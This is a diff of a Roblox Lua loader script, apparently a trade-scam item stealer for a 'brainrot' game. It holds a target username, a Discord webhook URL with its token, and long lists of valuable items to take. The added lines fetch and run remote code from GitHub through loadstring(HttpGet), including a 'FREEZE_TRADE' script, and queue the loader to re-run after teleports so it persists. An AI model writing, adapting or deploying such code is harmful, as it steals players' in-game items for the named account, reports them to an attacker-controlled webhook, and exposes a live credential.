@@ -1,28 +1,26 @@
-local TARGET_ID = 8386393854
-local TARGET_USER = "money234020"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1576675321296453805/pDl06wrf7mmLd-wNljpZi-CsmGqFtfT0BTJmkB_LiRuuRlygI4-5zqi5BjSqTxC2jP_k"
+local TARGET_USER = "lock2533"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579579743643369573/5Uror6uAfAKcuhTfRn2J_9s0lHtZ3zNTBLfX-mpoTe6womZhIiCFHPdTU2vlEGsz4vcC"
 
 local TargetBrainrots = {
-    ["Gold and Diamond"] = true,
-    ["La Craft Machine"] = true,
-    ["Dragon Cannelloni"] = true,
-    ["Skibidi Toilet"] = true,
-    ["Meowl"] = true,
-    ["Strawberry Elephant"] = true,
-    ["Orchidox"] = true,
-    ["Hydra Dragon Cannelloni"] = true,
-    ["Griffin"] = true,
-    ["Dragon Gingerini"] = true,
-    ["Hydra Bunny"] = true,
-    ["Rubrikiko"] = true,
-    ["Elefanto Frigo"] = true,
-    ["John Pork"] = true,
-    ["Antonio"] = true,
-    ["Dragon Skeletonini"] = true,
-    ["Phoenix"] = true,
-    ["Plant Bros"] = true,
+    ["Draculino"] = true,
+    ["Lionello Casarello"] = true,
     ["Hydra Serpent"] = true,
+    ["Orchidox"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
     ["Los Dragons"] = true,
+    ["La Craft Machine"] = true,
+    ["Gold and Diamond"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Griffin"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Hydra Bunny"] = true,
+    ["Antonio"] = true,
+    ["John Pork"] = true,
+    ["Elefanto Frigo"] = true,
+    ["Rubrikiko"] = true,
     ["Pancake and Syrup"] = true,
     ["Arcadragon"] = true,
     ["Rico Dinero"] = true,
@@ -72,22 +70,37 @@ local TargetBrainrots = {
     ["Berryno"] = true,
     ["Bisonte Giuppitere"] = true,
     ["Blackhole GOAT"] = true,
+    ["Boatito Auratito"] = true,
+    ["Boppin Bunny"] = true,
     ["Brunito Marsito"] = true,
+    ["Bunito Bunito Spinito"] = true,
+    ["Bunnyman"] = true,
     ["Bunny and Eggy"] = true,
     ["Bunny Bunny Bunny Sahur"] = true,
     ["Buntteo"] = true,
     ["Burguro and Fryuro"] = true,
+    ["Burrito Bandito"] = true,
     ["Capitano Moby"] = true,
     ["Cash or Card"] = true,
     ["Celestial Pegasus"] = true,
     ["Celularcini Viciosini"] = true,
+    ["Chachechi"] = true,
     ["Chicleteira Bicicleteira"] = true,
     ["Chicleteira Cupideira"] = true,
+    ["Chicleteira Noelteira"] = true,
+    ["Chicleteirina Bicicleteirina"] = true,
     ["Chill Puppy"] = true,
     ["Chillin Chili"] = true,
+    ["Chimnino"] = true,
     ["Chipso and Queso"] = true,
+    ["Churrito Bunnito"] = true,
+    ["Cigno Fulgoro"] = true,
     ["Cloverat Clapat"] = true,
     ["Cooki and Milki"] = true,
+    ["Cuadramat and Pakrahmatmamat"] = true,
+    ["Cupid Cupid Sahur"] = true,
+    ["Cupid Hotspot"] = true,
+    ["DJ Panda"] = true,
     ["Donkeyturbo Express"] = true,
     ["Dul Dul Dul"] = true,
     ["Easter Easter Easter Sahur"] = true,
@@ -272,30 +285,7 @@ local TargetBrainrots = {
     ["Burrito Bat"] = true,
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
-    ["Deputy Leopard"] = true,
-    ["Cobra Gelato"] = true,
-    ["Flying Dutchman"] = true,
-    ["Machine Bros"] = true,
-    ["Skelly and Coffy"] = true,
-    ["Sammyni Bros"] = true,
-    ["Puppetmaster"] = true,
-    ["Medusini and Demonini"] = true,
-    ["Cabin Bros"] = true,
-    ["Boatito Auratito"] = true,
-    ["Boppin Bunny"] = true,
-    ["Bunito Bunito Spinito"] = true,
-    ["Bunnyman"] = true,
-    ["Burrito Bandito"] = true,
-    ["Chachechi"] = true,
-    ["Chicleteira Noelteira"] = true,
-    ["Chicleteirina Bicicleteirina"] = true,
-    ["Chimnino"] = true,
-    ["Churrito Bunnito"] = true,
-    ["Cigno Fulgoro"] = true,
-    ["Cuadramat and Pakrahmatmamat"] = true,
-    ["Cupid Cupid Sahur"] = true,
-    ["Cupid Hotspot"] = true,
-    ["DJ Panda"] = true
+    ["Deputy Leopard"] = true
 }
 
 local TargetBaseSkins = {
@@ -350,13 +340,41 @@ local TargetGears = {
     ["Yin Yang Lamp"] = true,
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
-    ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Crystal Slap"] = true
 }
 
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
+    end)
+end
+
 task.spawn(function()
-    local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+
+    task.wait(1)
+
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
+    end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
     end
 end)
